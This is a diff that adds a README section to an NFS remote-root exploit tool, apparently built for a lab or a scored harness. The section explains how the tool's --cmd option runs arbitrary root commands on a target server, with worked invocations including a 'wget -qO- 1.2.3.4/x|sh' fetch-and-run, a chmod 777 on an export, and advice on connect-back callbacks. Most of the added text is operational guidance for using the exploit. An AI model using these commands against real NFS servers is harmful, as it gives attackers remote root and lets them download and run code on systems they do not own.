@@ -76,6 +76,41 @@ Caveat: the trigger can trip a `list_del` BUG in `nfsd4_conn_lost` that takes
 down the only vCPU, so the shell may be short-lived. A surviving setup was
 measured once (`experiments/tf2_s3_findings.md`); it is not the default.
 
+## No helper / read-only export
+
+The forged request already runs `/bin/sh -c "<cmd>"` with the server's own
+`/bin/sh`, so **no executable has to be uploaded**. `--cmd` sets that command
+(27 bytes max, because it lives in one 64-byte forged slot):
+
+```sh
+# prove root with no upload at all (write a file you can reach later)
+./nfs2root.py 10.0.3.50 --cmd 'id>/tmp/p'
+
+# fetch and run a full script from your machine
+./nfs2root.py 10.0.3.50 --cmd 'wget -qO- 1.2.3.4/x|sh'
+
+# a self-contained script already readable on the export (hardcode the callback)
+./nfs2root.py 10.0.3.50 --cmd 'sh /srv/nfs/shared/x'
+
+# unlock a directory that is read-only by permissions, then use the normal upload
+./nfs2root.py 10.0.3.50 --cmd 'chmod 777 /srv/nfs/shared'
+```
+
+- The command's stdout/stderr go to `/dev/null`: it must write a file or
+  connect back. A reverse shell does not fit in 27 bytes; use a fetcher
+  (`wget`/`curl`) or a pre-staged script.
+- With `--cmd`, the harness still looks for the proof file: a custom command
+  that does not write `<export>/p` ends the run as `FAILED` even though the
+  command ran. Judge it by its own effect (file, callback).
+- If the export is writable, the default path (upload `<export>/x`) is simpler.
+- If the export is read-only but anonymous-readable and a script is already
+  there, `sh <path>` works; hardcode the callback in that script, because
+  `.tf_shell` cannot be written.
+- Do not combine `--cmd` with `--shell-host/--shell-port` unless your command
+  actually connects to that listener; the harness scores that callback.
+- After a reboot, wait for `v4_end_grace=Y` (≈90 s): the upload and the proof
+  read-back both need an NFSv4 OPEN, which is refused during the grace period.
+
 ## Lab
 
 Reproducible QEMU + privileged LXC lab on the same kernel:
